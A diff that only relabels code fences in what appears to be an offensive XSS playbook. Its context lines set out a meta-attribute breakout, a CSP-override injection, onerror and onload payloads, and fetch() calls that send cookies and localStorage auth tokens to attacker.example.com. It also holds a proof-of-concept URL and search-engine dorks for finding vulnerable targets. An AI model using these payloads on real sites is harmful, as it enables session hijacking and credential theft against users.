@@ -26,7 +26,7 @@ allows event-handler-bearing tags (`<img onerror>`, `<svg onload>`).
 
 2. **Confirm attr breakout.**
 
-   ```
+   ```text
    ?v=test"><x
    # If response: <meta content="test"><x" />
    # Breakout confirmed
@@ -34,20 +34,20 @@ allows event-handler-bearing tags (`<img onerror>`, `<svg onload>`).
 
 3. **Inject CSP override meta tag** (head injection, before existing CSP):
 
-   ```
+   ```text
    ?v="><meta http-equiv="Content-Security-Policy" content="default-src * 'unsafe-inline' 'unsafe-eval'"><script>alert(document.cookie)</script><!--
    ```
 
 4. **Fallback event-handler injection:**
 
-   ```
+   ```text
    ?v="><img src=x onerror=alert(document.cookie)><!--
    ?v="><svg onload=alert(document.cookie)><!--
    ```
 
 5. **Upgrade to meaningful payload:**
 
-   ```
+   ```text
    ?v="><img src=x onerror=fetch('https://attacker.example.com/?c='+encodeURIComponent(document.cookie))><!--
    ?v="><img src=x onerror=fetch('https://attacker.example.com/?t='+encodeURIComponent(localStorage.getItem('auth_token')))><!--
    ```
@@ -82,7 +82,7 @@ curl -s "https://target.example.com/page?v=CANARY%22TEST" | grep -i 'CANARY'
 
 **POC:**
 
-```
+```text
 https://target.example.com/page?v="><img src=x onerror=fetch('https://attacker.example.com/?c='+encodeURIComponent(document.cookie))><!--
 ```
 
@@ -96,7 +96,7 @@ https://target.example.com/page?v="><img src=x onerror=fetch('https://attacker.e
 
 ## Discovery via Search Engine Dorks
 
-```
+```text
 site:target.example.com inurl:"v=" OR inurl:"version=" OR inurl:"year="
 site:target.example.com inurl:"og=" OR inurl:"image="
 ```
